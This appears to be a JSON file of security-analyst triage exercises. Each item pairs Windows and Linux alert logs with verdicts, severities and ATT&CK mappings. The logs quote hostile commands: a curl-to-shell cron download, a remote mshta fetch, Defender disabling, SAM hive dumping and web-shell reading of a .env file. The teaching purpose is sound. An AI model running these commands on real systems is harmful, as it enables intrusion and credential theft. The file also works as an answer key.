+   "category": "identity",
+   "time": "2026-09-15 05:40:00",
+   "fields": {
+    "client_ip": "198.51.100.23",
+    "event": "user.session.start · FAILURE · INVALID_CREDENTIALS",
+    "distinct_users": "46",
+    "attempts_per_user": "1",
+    "window": "11 min",
+    "user_agent": "python-requests/2.31.0",
+    "successes_from_ip": "0"
+   },
+   "context": [
+    "198.51.100.23 is a hosting provider address, never seen for Kestrel before."
+   ],
+   "verdict": "true_positive",
+   "severity": "medium",
+   "technique": "T1110.003",
+   "also_techniques": [],
+   "summary": "Many users, one password each: spraying (T1110.003). One user, many passwords: guessing (T1110.001). Severity is medium because it is a real attack with no success yet; it rises to high the moment one attempt succeeds."
+  },
+  {
+   "id": "gar-23",
+   "title": "MFA push flood followed by approval",
+   "source": "Okta System Log · Push fatigue pattern",
+   "category": "identity",
+   "time": "2026-09-15 23:58:12",
+   "fields": {
+    "user": "cflores@kestreldynamics.com",
+    "client_ip": "203.0.113.77 (geo: outside US)",
+    "events": "14 × user.mfa.okta_verify.deny_push in 9 min, then 1 × ALLOW",
+    "after_approval": "user.session.start SUCCESS → WorkSuite Mail, PayStream",
+    "password_step": "Correct password on every attempt",
+    "device": "New, unmanaged"
+   },
+   "context": [
+    "cflores is based in Phoenix; the last normal sign-in was 17:02 from the usual home IP."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1621",
+   "also_techniques": [],
+   "summary": "Bombarding someone with push prompts until they accept is T1621. Turning on number matching makes this much harder. The password was right on every attempt, so ask where it leaked from, such as an earlier phish."
+  },
+  {
+   "id": "gar-24",
+   "title": "Inbox rule forwards payment emails externally",
+   "source": "WorkSuite Mail audit · New-InboxRule",
+   "category": "identity",
+   "time": "2026-09-15 09:31:55",
+   "fields": {
+    "user": "jmorales@kestreldynamics.com",
+    "operation": "New-InboxRule",
+    "rule_name": "..",
+    "conditions": "SubjectOrBodyContainsWords: invoice, payment, wire, remittance",
+    "actions": "ForwardTo: ap-archive@mailbox.example.net; MarkAsRead: True; MoveToFolder: RSS Subscriptions",
+    "client_ip": "192.0.2.140",
+    "session": "Started 09:12 from 192.0.2.140 after correct password + MFA approved"
+   },
+   "context": [
+    "jmorales normally signs in from 10.10.20.41 / Denver.",
+    "External auto-forwarding is not allowed by Kestrel policy."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1114.003",
+   "also_techniques": [],
+   "summary": "Auto-forwarding mail out is T1114.003. Hiding the messages is a second technique, T1564.008 Email Hiding Rules, worth adding to your notes. This is how attackers watch invoice threads before sending a fake \"new bank details\" email."
+  },
+  {
+   "id": "gar-25",
+   "title": "Impossible travel: Denver then Amsterdam in 12 minutes",
+   "source": "Okta System Log · Velocity anomaly",
+   "category": "identity",
+   "time": "2026-09-15 14:44:03",
+   "fields": {
+    "user": "sturner@kestreldynamics.com",
+    "signin_1": "14:31 · 10.10.20.50 via VPN gateway 198.51.100.10 · geo Denver, US",
+    "signin_2": "14:43 · 198.51.100.200 · geo Amsterdam, NL",
+    "mfa": "satisfied (Okta Verify, number match) on both",
+    "device_id": "same managed device (DEN-LT-1050) on both",
+    "asn_2": "Kestrel secure web gateway provider"
+   },
+   "context": [
+    "198.51.100.200 is listed in the Okta network zone \"Corp SWG egress\".",
+    "The SWG provider routes some sessions through its EU nodes during load balancing."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1078.004",
+   "also_techniques": [],
+   "summary": "Impossible-travel rules map to stolen cloud credentials (T1078.004). They are noisy because VPNs, proxies and mobile carriers move apparent location. Device ID and corporate IP ranges are the fastest way to settle it."
+  },
+  {
+   "id": "gar-26",
+   "title": "Mshta launched from the Run dialog with a remote HTA",
+   "source": "Sysmon · Event ID 1 (Process Create)",
+   "category": "endpoint",
+   "time": "2026-10-05 09:14:21",
+   "fields": {
+    "Computer": "DEN-LT-1033.kestrel.local",
+    "User": "KESTREL\\lchen",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "CommandLine": "mshta.exe http://198.51.100.44/v/verify.hta # I am not a robot - Verification ID: 4821",
+    "RunMRU (Sysmon 13)": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\a = \"mshta.exe http://198.51.100.44/v/verify.hta # I am not a robot - Verification ID: 4821\\1\"",
+    "IntegrityLevel": "Medium"
+   },
+   "context": [
+    "Browser history: chrome.exe loaded https://docs-portal.example.net/view/invoice at 09:13:40.",
+    "Web proxy 09:14:22: GET http://198.51.100.44/v/verify.hta by mshta.exe → 403 BLOCKED (category: Uncategorized).",
+    "Halberd EDR: mshta.exe exited after 6 s with no child processes and no other network connections."
+   ],
+   "verdict": "true_positive",
+   "severity": "medium",
+   "technique": "T1218.005",
+   "also_techniques": [],
+   "summary": "Abusing mshta.exe to run attacker script under a trusted Microsoft binary is T1218.005. The social engineering that got the user to paste it is T1204.004 (Malicious Copy and Paste), worth adding to the case notes, but the detection fired on mshta. The attack was real, so it is a true positive; severity is medium rather than high because the proxy stopped the payload."
+  },
+  {
+   "id": "gar-27",
+   "title": "New auto-start service running as LocalSystem",
+   "source": "Windows System · Event ID 7045",
+   "category": "endpoint",
+   "time": "2026-10-06 14:22:08",
+   "fields": {
+    "Computer": "DEN-WS-2022.kestrel.local",
+    "ServiceName": "Velociraptor",
+    "ImagePath": "\"C:\\Program Files\\Velociraptor\\Velociraptor.exe\" --config \"C:\\Program Files\\Velociraptor\\client.config.yaml\" service run",
+    "ServiceType": "user mode service",
+    "StartType": "auto start",
+    "AccountName": "LocalSystem",
+    "Installer": "msiexec.exe /i \\\\DEN-FS01\\SecTools$\\velociraptor-kestrel-0.73.msi /qn (launched by svc_dfir via Type 3 logon from 10.10.10.72)"
+   },
+   "context": [
+    "Change CHG-2402 (approved): \"Deploy Velociraptor DFIR client to Engineering workstations, 6–8 Oct, owner A. Grant (Security)\".",
+    "The same service appeared on 141 other Engineering workstations between 14:00 and 14:40.",
+    "Velociraptor.exe hash matches the binary inside the MSI on the SecTools$ share; 10.10.10.72 is the Security team's deployment server."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1543.003",
+   "also_techniques": [],
+   "summary": "Creating a service that starts at boot is persistence, T1543.003. Running a one-off command through a temporary service, as PsExec does, is T1569.002, which is why that alert mapped differently. Attackers install remote-access agents as services too, so authorization comes from the change record, the fleet-wide pattern and the matching hash, not from the tool sounding friendly."
+  },
+  {
+   "id": "gar-28",
+   "title": "Web server worker spawned a shell on the DMZ host",
+   "source": "Halberd EDR (Linux) · Web server process spawned shell",
+   "category": "endpoint",
+   "time": "2026-10-07 03:15:47",
+   "fields": {
+    "host": "DEN-WEB01 (DMZ, Ubuntu 22.04)",
+    "user": "www-data",
+    "parent": "php-fpm: pool portal (/usr/sbin/php-fpm8.1)",
+    "process": "/bin/sh",
+    "command_line": "sh -c \"id; uname -a; cat /var/www/portal/.env\"",
+    "script": "/var/www/portal/public/uploads/invoices/inv_7731.php (created 03:12:09 by php-fpm)",
+    "nginx_access": "203.0.113.58 \"POST /uploads/invoices/inv_7731.php HTTP/1.1\" 200 1184"
+   },
+   "context": [
+    "The supplier portal's invoice upload is meant to accept PDF files only.",
+    "php-fpm has not spawned a shell on DEN-WEB01 in 90 days of EDR history.",
+    "/var/www/portal/.env holds the portal's database connection string and password."
+   ],
+   "verdict": "true_positive",
+   "severity": "critical",
+   "technique": "T1505.003",
+   "also_techniques": [],
+   "summary": "A script planted in the web root that gives an attacker command execution is a web shell, T1505.003. The upload flaw that let it land is T1190, and the shell commands themselves are T1059.004; both belong in the notes, but the detection is the web server running attacker commands. Code execution on an internet-facing server with credentials already read is critical."
+  },
+  {
+   "id": "gar-29",
+   "title": "Local account created via net.exe",
+   "source": "Halberd EDR · Custom IOA \"net user account creation\"",
+   "category": "endpoint",
+   "time": "2026-10-08 10:31:12",
+   "fields": {
+    "host": "DEN-LT-1112",
+    "user": "KESTREL\\ksingh",
+    "process": "C:\\Windows\\System32\\net.exe",
+    "command_line": "net user jmorales /domain",
+    "parent": "C:\\Windows\\System32\\cmd.exe",
+    "rule_logic": "process_name IN (net.exe, net1.exe) AND command_line MATCHES \"user\\s+\\S+\\s+\\S+\""
+   },
+   "context": [
+    "ksingh is a Help Desk technician.",
+    "Ticket REQ-50688 (10:24): \"jmorales locked out, password expired?\" assigned to ksingh.",
+    "No Event 4720 (user account created) on DEN-LT-1112 or on any domain controller in the last 24 hours."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1136.001",
+   "also_techniques": [],
+   "summary": "The rule exists to catch T1136.001, an attacker adding a local account for persistence. That never happened: the command was a read-only lookup, and the 4720 event that every real account creation writes is missing. When a rule is a loose command-line pattern, compare the actual switches with what the rule is meant to catch before deciding anything else."
+  },
+  {
+   "id": "gar-30",
+   "title": "Permanent WMI event subscription created",
+   "source": "Sysmon · Event ID 20 (WmiEventConsumer activity)",
+   "category": "endpoint",
+   "time": "2026-10-09 16:48:33",
+   "fields": {
+    "Computer": "DEN-WS-2014.kestrel.local",
+    "User": "KESTREL\\kbrooks",
+    "Operation": "Created",
+    "Name": "\"WindowsUpdateCheck\"",
+    "Type": "Command Line",
+    "Destination": "\"powershell.exe -nop -w hidden -File C:\\ProgramData\\WinUpd\\wu.ps1\"",
+    "Sysmon 19 (filter)": "Name \"WindowsUpdateCheck\", EventNamespace root\\cimv2, Query: SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System' AND TargetInstance.SystemUpTime >= 240 AND TargetInstance.SystemUpTime < 325",
+    "Sysmon 21 (binding)": "Consumer CommandLineEventConsumer.Name=\"WindowsUpdateCheck\" ↔ Filter __EventFilter.Name=\"WindowsUpdateCheck\""
+   },
+   "context": [
+    "kbrooks is a Quality Engineer with local admin on this workstation under a legacy exception.",
+    "C:\\ProgramData\\WinUpd\\wu.ps1 was created at 16:47 by powershell.exe; it is not part of any Kestrel package.",
+    "No software in Kestrel's inventory registers WMI consumers on workstations."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1546.003",
+   "also_techniques": [],
+   "summary": "WMI event subscriptions survive reboots and have no file in a Run key or task folder, which is why attackers like them: T1546.003. T1047 is using WMI to run something now (for example wmic process call create), not leaving a standing trigger. Sysmon Events 19, 20 and 21 together are the full picture: filter, consumer and the binding that joins them."
+  },
+  {
+   "id": "gar-31",
+   "title": "Defender real-time protection turned off by PowerShell",
+   "source": "Microsoft Defender Antivirus · Event ID 5001",
+   "category": "endpoint",
+   "time": "2026-10-12 19:02:55",
+   "fields": {
+    "Computer": "DEN-LT-1083.kestrel.local",
+    "EventID": "5001 — Real-time Protection is disabled",
+    "Preceding 5007": "New value: HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Real-Time Protection\\DisableRealtimeMonitoring = 0x1",
+    "Process (Halberd)": "powershell.exe -w hidden -c \"Set-MpPreference -DisableRealtimeMonitoring $true -DisableIOAVProtection $true -DisableScriptScanning $true\"",
+    "Parent": "C:\\Users\\rkhan\\AppData\\Local\\Temp\\7zS4C21\\setup_helper.exe (unsigned)",
+    "User / Integrity": "KESTREL\\rkhan / High"
+   },
+   "context": [
+    "setup_helper.exe came from PDFStudioPro_2026_full_crack.zip, downloaded in Chrome at 18:57.",
+    "rkhan is a Field Service technician; Field Service laptops keep local admin, and Tamper Protection is not enforced on that device group (exception EXC-114).",
+    "Halberd: setup_helper.exe connected to 203.0.113.19:443 at 19:03:10."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1685",
+   "also_techniques": [],
+   "summary": "Turning off security tooling is T1685 (Disable or Modify Tools), which replaced T1562.001 in current ATT&CK. The registry value changed underneath, but the intent is impairing a defence, so T1112 is not the best fit; adding a scan exclusion instead would be T1564.012. Tamper Protection blocks exactly this command, which is why that exception is worth raising with the endpoint team."
+  },
+  {
+   "id": "gar-32",
+   "title": "Rundll32 executed with a path in the user Temp folder",
+   "source": "Halberd EDR · \"Rundll32 from user-writable path\"",
+   "category": "endpoint",
+   "time": "2026-10-13 11:20:40",
+   "fields": {
+    "host": "DEN-LT-1036",
+    "user": "KESTREL\\owilson",
+    "parent": "C:\\Windows\\explorer.exe",
+    "command_line": "C:\\Windows\\System32\\rundll32.exe \"C:\\Program Files\\Windows Photo Viewer\\PhotoViewer.dll\", ImageView_Fullscreen C:\\Users\\owilson\\AppData\\Local\\Temp\\Temp1_site_photos.zip\\IMG_0412.jpg",
+    "rule_logic": "process_name = rundll32.exe AND command_line CONTAINS \"\\AppData\\Local\\Temp\\\"",
+    "modules_loaded (Sysmon 7)": "PhotoViewer.dll (Microsoft, signed) and System32 DLLs only; no module loaded from AppData",
+    "children / network": "none / none"
+   },
+   "context": [
+    "Desktop standard: Windows Photo Viewer is the default .jpg handler on Kestrel laptops.",
+    "Email gateway: owilson received site_photos.zip from a known supplier contact at 11:17; sandbox verdict clean (12 JPEG images)."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1218.011",
+   "also_techniques": [],
+   "summary": "The rule is meant to catch T1218.011: rundll32 running an attacker DLL dropped in a user-writable folder. Here the loaded DLL is legitimate and the suspicious path is just the file being viewed, so the behaviour never happened. Read which part of a command line is the code being executed and which part is data handed to it."
+  },
+  {
+   "id": "gar-33",
+   "title": "Remote desktop support tool session started",
+   "source": "Halberd EDR · Remote access tool execution",
+   "category": "endpoint",
+   "time": "2026-10-14 10:09:31",
+   "fields": {
+    "host": "DEN-LT-1045",
+    "user": "NT AUTHORITY\\SYSTEM (session for KESTREL\\gwood)",
+    "process": "C:\\Program Files (x86)\\ScreenConnect Client (7c2a91e0d4b35f18)\\ScreenConnect.ClientService.exe",
+    "command_line": "\"…\\ScreenConnect.ClientService.exe\" \"?e=Support&y=Guest&h=support.kestreldynamics.com&p=8041&s=3f9b6c1e-52a4-4e07-9d1a-6b0c2e8f7a15&k=…\"",
+    "network": "support.kestreldynamics.com (198.51.100.30):8041",
+    "technician": "ksingh (Help Desk), joined 10:09:44"
+   },
+   "context": [
+    "Ticket REQ-50731 opened by gwood at 10:02: \"Excel add-in crashes on launch, please remote in\". Assigned to ksingh.",
+    "IT standard: the self-hosted ScreenConnect instance at support.kestreldynamics.com is the approved remote support tool."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1219.002",
+   "also_techniques": [],
+   "summary": "Remote desktop software used for command and control is T1219.002, and attackers love it because it is signed and allowed. The deciding field is the relay host in the command line: Kestrel's own instance plus a matching ticket is help desk work, while the same client pointing at an unknown instance would be a serious true positive. T1021.001 would be native RDP, not a third-party tool."
+  },
+  {
+   "id": "gar-34",
+   "title": "Mass file rename and ransom note on engineering share",
+   "source": "Halberd EDR · Ransomware behaviour (mass rename + note)",
+   "category": "endpoint",
+   "time": "2026-10-15 04:44:02",
+   "fields": {
+    "host": "DEN-WS-2017",
+    "user": "KESTREL\\pmiller",
+    "process": "C:\\ProgramData\\Intel\\igfxsvc.exe (unsigned, first seen 04:31)",
+    "files_renamed": "6,412 in 4 min (local D:\\ and \\\\DEN-FS01\\Engineering\\)",
+    "rename_example": "Bracket_Assembly_rev4.sldprt → Bracket_Assembly_rev4.sldprt.kd7x",
+    "write_entropy": "7.99 bits/byte",
+    "note_created": "README_RESTORE_FILES.txt in 218 folders: \"Your network has been encrypted. Do not rename files. Contact decrypt-help@mailbox.example.org with ID 7F3A-22C1.\""
+   },
+   "context": [
+    "DEN-FS01 share monitor: .kd7x files appearing in \\\\Engineering\\Programs\\ since 04:41 and still rising.",
+    "pmiller works day shift; no interactive logon on DEN-WS-2017 since 17:30 yesterday."
+   ],
+   "verdict": "true_positive",
+   "severity": "critical",
+   "technique": "T1486",
+   "also_techniques": [],
+   "summary": "Encrypting files and demanding payment is T1486, the impact stage of ransomware. T1485 is destroying data with no intent to give it back, and T1490 (deleting shadow copies) usually comes just before. Every minute counts here: containment comes before investigation, because isolating the host stops the encryption of the share."
+  },
+  {
+   "id": "gar-35",
+   "title": "Registry hives saved to disk with reg.exe",
+   "source": "Sysmon · Event ID 1 (Process Create)",
+   "category": "endpoint",
+   "time": "2026-10-16 13:04:19",
+   "fields": {
+    "Computer": "DEN-LT-1077.kestrel.local",
+    "User": "KESTREL\\dwatts",
+    "IntegrityLevel": "High",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "CommandLine": "reg.exe save HKLM\\SAM C:\\Users\\Public\\s.dat /y",
+    "FollowedBy": "reg.exe save HKLM\\SYSTEM C:\\Users\\Public\\y.dat /y (2 s later)"
+   },
+   "context": [
+    "Sysmon Event ID 11 at 13:04:31: C:\\Users\\Public\\sy.zip created by powershell.exe (Compress-Archive of s.dat and y.dat).",
+    "dwatts is a Software Developer with local admin rights for tooling installs. No IT ticket mentions DEN-LT-1077.",
+    "The laptop has the same local Administrator password as 40 other developer laptops (LAPS not yet rolled out to this group)."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1003.002",
+   "also_techniques": [],
+   "summary": "Dumping local account hashes from the Security Account Manager is T1003.002. Reading registry keys (T1012) or finding passwords stored in the registry (T1552.002) are different goals, and zipping the files (T1560.001) is a later staging step. Admin rights explain how it was possible, not why it is acceptable: watch for SAM and SYSTEM saved together."
+  },
+  {
+   "id": "gar-36",
+   "title": "Download piped to a shell on the build server",
+   "source": "Halberd EDR (Linux) · \"Download piped to shell interpreter\"",
+   "category": "endpoint",
+   "time": "2026-10-19 15:37:02",
+   "fields": {
+    "host": "den-bld01.kestrel.local",
+    "user": "jenkins",
+    "parent": "/usr/bin/java (Jenkins agent, job \"tools-image-build\" #418)",
+    "process": "/bin/sh",
+    "command_line": "sh -c \"curl -fsSL https://swrepo.kestrel.local/tools/helm-v3.15.2-linux-amd64.tar.gz | sha256sum\"",
+    "rule_logic": "command_line MATCHES \"(curl|wget)[^|]*\\|\\s*(ba|z)?sh\"",
+    "children": "curl, /usr/bin/sha256sum"
+   },
+   "context": [
+    "Build log #418: \"computed 5d0c9e… matches helm-v3.15.2.sha256 — checksum OK\", then the archive is downloaded again and extracted into the image.",
+    "swrepo.kestrel.local is the internal software repository."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1059.004",
+   "also_techniques": [],
+   "summary": "The rule hunts curl | sh, piping remote content straight into a Unix shell, which maps to T1059.004. Hashing a download before trusting it is the opposite of that: good hygiene. Before you trust a regex hit, check what actually received the pipe; the child process list settles it."
+  },
+  {
+   "id": "gar-37",
+   "title": "Unknown process read browser password stores",
+   "source": "Halberd EDR · Sensitive file read: browser credential stores",
+   "category": "endpoint",
+   "time": "2026-10-20 12:51:16",
+   "fields": {
+    "host": "DEN-LT-1029",
+    "user": "KESTREL\\ahill",
+    "process": "C:\\Users\\ahill\\AppData\\Local\\Temp\\RarSFX0\\font_installer.exe (unsigned)",
+    "parent": "C:\\Users\\ahill\\Downloads\\Invoice_Viewer_Setup.exe",
+    "files_read": "…\\Chrome\\User Data\\Local State; …\\Chrome\\User Data\\Default\\Login Data; …\\Edge\\User Data\\Default\\Login Data; …\\Firefox\\Profiles\\k3x9.default-release\\logins.json; …\\key4.db",
+    "api_calls": "CryptUnprotectData ×2 (on the encrypted_key value from each Local State)",
+    "afterwards": "Wrote %TEMP%\\0f3a.zip (212 KB), then HTTPS POST of 214 KB to 192.0.2.150:443"
+   },
+   "context": [
+    "Neither the Cookies databases nor any session token files were opened.",
+    "font_installer.exe and Invoice_Viewer_Setup.exe have no match in the software inventory."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1555.003",
+   "also_techniques": [],
+   "summary": "Stealing saved passwords from browsers is T1555.003. It would be T1539 if the Cookies files or session tokens had been taken, which the context rules out, and T1552.001 covers plaintext credentials left in ordinary files. Infostealers are often the first step of a bigger intrusion, so treat every saved credential as exposed."
+  },
+  {
+   "id": "gar-38",
+   "title": "Interactive root shell via sudo on Linux server",
+   "source": "Linux auth.log · \"sudo to root shell\"",
+   "category": "endpoint",
+   "time": "2026-10-21 18:06:44",
+   "fields": {
+    "host": "den-mon01.kestrel.local",
+    "message": "sudo:   mreyes : TTY=pts/1 ; PWD=/home/mreyes ; USER=root ; COMMAND=/bin/bash",
+    "session": "sshd: Accepted publickey for mreyes from 10.10.20.21 port 50412 ssh2 (18:05:58)",
+    "commands (auditd, auid=mreyes)": "apt-get install --only-upgrade prometheus-node-exporter; systemctl restart prometheus-node-exporter",
+    "sudoers": "mreyes is in group linux-admins (%linux-admins ALL=(ALL) ALL)"
+   },
+   "context": [
+    "Change CHG-2433 (approved): \"Upgrade node_exporter on monitoring hosts, 21 Oct 18:00–19:00, owner M. Reyes\".",
+    "10.10.20.21 is DEN-LT-1021, mreyes's laptop. mreyes is a Systems Administrator."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1548.003",
+   "also_techniques": [],
+   "summary": "Abusing sudo to run as root is T1548.003; T1548.002 is the Windows UAC equivalent. The rule cannot tell an attacker who stole an admin's key from the admin, so you check the account, source and commands against the change record. Use what auditd recorded under the admin's auid, not just the sudo line, to confirm the work matches the ticket."
+  },
+  {
+   "id": "gar-39",
+   "title": "SSH authorized_keys modified for a service account",
+   "source": "auditd · key=\"ssh_keys\"",
+   "category": "endpoint",
+   "time": "2026-10-22 02:13:27",
+   "fields": {
+    "host": "den-bld01.kestrel.local",
+    "path": "/var/lib/jenkins/.ssh/authorized_keys (nametype=CREATE)",
+    "syscall": "openat · success=yes · comm=\"sh\" exe=\"/usr/bin/dash\"",
+    "ids": "auid=4294967295 (unset) uid=jenkins",
+    "process_tree": "java (Jenkins controller) → sh -c \"mkdir -p ~/.ssh; echo ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI…Qz op@node7 >> ~/.ssh/authorized_keys\"",
+    "sshd (+6 min)": "Accepted publickey for jenkins from 10.10.20.88 port 51544 ssh2: ED25519 SHA256:q7Xc…"
+   },
+   "context": [
+    "The jenkins account has never logged in over SSH; build agents connect outbound to the controller.",
+    "10.10.20.88 is DEN-LT-1088, a Marketing laptop.",
+    "Jenkins audit log: a Groovy script was run from the Script Console at 02:12 by an admin session from 10.10.20.88."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1098.004",
+   "also_techniques": [],
+   "summary": "Adding a key to authorized_keys gives an attacker a password-free way back in that survives password resets: T1098.004. The SSH logon that followed is T1021.004 and worth noting, but the alert fired on the key being planted. Watching .ssh folders with auditd is cheap and catches this reliably."
+  },
+  {
+   "id": "gar-40",
+   "title": "bitsadmin transfer job created by SYSTEM",
+   "source": "Sysmon · Event ID 1 (Process Create)",
+   "category": "endpoint",
+   "time": "2026-10-23 07:12:50",
+   "fields": {
+    "Computer": "DEN-WS-2031.kestrel.local",
+    "User": "NT AUTHORITY\\SYSTEM",
+    "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+    "CommandLine": "bitsadmin.exe /transfer KD-DriverPack /download /priority normal https://swrepo.kestrel.local/drivers/z4-g5-2026.10.cab C:\\Windows\\Temp\\KD\\z4-g5-2026.10.cab",
+    "ParentCommandLine": "powershell.exe -ExecutionPolicy AllSigned -File \\\\kestrel.local\\SYSVOL\\kestrel.local\\scripts\\Update-DriverPack.ps1",
+    "script_signer": "CN=Kestrel Dynamics IT Code Signing"
+   },
+   "context": [
+    "GPO \"WS - Driver pack refresh\" (startup script) is linked to the Engineering Workstations OU; owner: Desktop Engineering.",
+    "Change CHG-2419 (approved): \"Z4 G5 driver pack refresh via startup script, 20–27 Oct\".",
+    "The .cab on disk matches the hash of the copy on swrepo.kestrel.local."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1197",
+   "also_techniques": [],
+   "summary": "Abusing Background Intelligent Transfer Service jobs to download or persist is T1197. It overlaps with T1105 (bringing files in), but the rule is about the BITS mechanism, which can also keep retrying and run a command when the job finishes. Attackers pick BITS because it is trusted and survives reboots; the internal source, signed parent and change record make this one IT housekeeping."
+  },
+  {
+   "id": "gar-41",
+   "title": "New crontab entry for the Grafana service account",
+   "source": "auditd · key=\"cron\"",
+   "category": "endpoint",
+   "time": "2026-10-26 22:40:05",
+   "fields": {
+    "host": "den-dev03.kestrel.local (10.30.5.23, lab VLAN)",
+    "path": "/var/spool/cron/crontabs/grafana",
+    "syscall": "rename · success=yes · comm=\"crontab\" exe=\"/usr/bin/crontab\"",
+    "ids": "auid=4294967295 (unset) uid=grafana",
+    "new_entry": "*/10 * * * * curl -fsSL http://198.51.100.120/.x/k.sh | sh >/dev/null 2>&1",
+    "followed_by": "/tmp/.ICE-unix/.k/kswapd0 using 390% CPU; connections to 198.51.100.121:3333"
+   },
+   "context": [
+    "den-dev03 is a developer sandbox VM with no production data. Grafana on it was exposed through a temporary port-forward for a vendor demo and still had the default admin password.",
+    "Monitoring: CPU on den-dev03 pinned at 100% since 22:41."
+   ],
+   "verdict": "true_positive",
+   "severity": "medium",
+   "technique": "T1053.003",
+   "also_techniques": [],
+   "summary": "Cron jobs re-run the attacker's download every ten minutes, so killing the miner alone does not work: T1053.003. The miner itself is T1496.001 (Compute Hijacking) and should go in the notes. Severity is medium, not high, because the host is a lab sandbox and the goal is commodity mining, but it still needs rebuilding."
+  },
+  {
+   "id": "gar-42",
+   "title": "Ransomware heuristic: mass reads followed by high-entropy writes",
+   "source": "Halberd EDR · Ransomware heuristic (entropy)",
+   "category": "endpoint",
+   "time": "2026-10-27 01:22:37",
+   "fields": {
+    "host": "DEN-BKP01",
+    "user": "NT AUTHORITY\\SYSTEM",
+    "process": "C:\\Program Files\\Halyard Backup\\hbagent.exe (signed: Halyard Software Inc., valid)",
+    "files_read": "48,210 files under \\\\DEN-FS01\\Engineering (read-only handles)",
+    "files_written": "3: D:\\Repository\\FS01\\2026-10-27\\FS01_Engineering.hbk, .hbk.idx, job.log",
+    "write_entropy": "7.98 bits/byte",
+    "source_files_modified / renamed": "0 / 0"
+   },
+   "context": [
+    "Nightly job \"FS01-Nightly\" starts at 01:00; backup policy requires AES-256 encryption at rest.",
+    "Change CHG-2441 upgraded the backup agent yesterday; the EDR exclusion was keyed to the old agent's hash."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1486",
+   "also_techniques": [],
+   "summary": "The rule is hunting T1486, encrypting victims' files so they cannot be used. Writing a new encrypted backup leaves the originals untouched, so the harmful behaviour never happened, which makes it a false positive rather than a benign true positive. Hash-based exclusions break at every upgrade; signer plus path is a sturdier choice."
+  },
+  {
+   "id": "gar-43",
+   "title": "tscon launched by SYSTEM through a new service",
+   "source": "Sysmon · Event ID 1 (Process Create)",
+   "category": "endpoint",
+   "time": "2026-10-28 22:41:09",
+   "fields": {
+    "Computer": "DEN-JMP01.kestrel.local",
+    "User": "NT AUTHORITY\\SYSTEM",
+    "Image": "C:\\Windows\\System32\\tscon.exe",
+    "CommandLine": "tscon 2 /dest:rdp-tcp#14",
+    "ParentCommandLine": "cmd.exe /k tscon 2 /dest:rdp-tcp#14",
+    "ParentParent": "C:\\Windows\\System32\\services.exe",
+    "Related 7045": "ServiceName TermSvcHelper · ImagePath cmd.exe /k tscon 2 /dest:rdp-tcp#14 · installed 22:40:58 (4697 SubjectUserName nbarnes)"
+   },
+   "context": [
+    "query session at 22:40 (Halberd): session 2 = mreyes (Disconnected since 19:12); rdp-tcp#14 = nbarnes (Active, from 10.10.20.93).",
+    "mreyes is a member of Domain Admins; nbarnes is a Help Desk technician with local admin on DEN-JMP01 only.",
+    "Within 2 minutes session 2 ran dsa.msc and net group \"Domain Admins\" /domain."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1563.002",
+   "also_techniques": [],
+   "summary": "Taking over another user's existing RDP session is T1563.002, RDP Hijacking. It is not T1021.001, because no new RDP logon with stolen credentials happened, and the service is only the vehicle to run tscon as SYSTEM, so T1543.003 is a side note. Admins leaving disconnected sessions on jump servers is what makes this possible; session time limits fix that."
+  },
+  {
+   "id": "gar-44",
+   "title": "Domain trust enumeration with nltest and AdFind",
+   "source": "Halberd EDR · AD reconnaissance tool chain",
+   "category": "endpoint",
+   "time": "2026-10-29 10:15:33",
+   "fields": {
+    "host": "DEN-PAW02",
+    "user": "KESTREL\\tchavez-adm",
+    "command_1": "nltest.exe /domain_trusts /all_trusts",
+    "command_2": "C:\\Tools\\AdFind\\AdFind.exe -sc trustdmp",
+    "command_3": "C:\\Tools\\AdFind\\AdFind.exe -gcb -sc trustdmp > \\\\DEN-FS01\\IT$\\Migration\\Wichita\\trusts_1029.txt",
+    "parent": "cmd.exe (interactive console session, logon type 2)"
+   },
+   "context": [
+    "Project \"Wichita domain consolidation\", change CHG-2377 (approved): AD trust and object inventory, 27 Oct–7 Nov, owner T. Chavez (Identity Engineering).",
+    "tchavez-adm is the admin account of tchavez and logs on only to privileged access workstations (DEN-PAW01/02).",
+    "AdFind.exe in C:\\Tools\\AdFind is on the approved admin-tool register; hash matches the register entry."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1482",
+   "also_techniques": [],
+   "summary": "Listing domain trusts is T1482; it shows an attacker which other forests and domains can be reached next. Account, group and computer discovery are separate techniques, which is why the trust-specific switches (/domain_trusts, -sc trustdmp) matter. The same three commands from a user laptop at night would be a top-priority true positive: the context is the verdict."
+  },
+  {
+   "id": "gar-45",
+   "title": "Signed application loaded an unsigned VERSION.dll from its own folder",
+   "source": "Sysmon · Event ID 7 (Image loaded)",
+   "category": "endpoint",
+   "time": "2026-11-02 09:58:41",
+   "fields": {
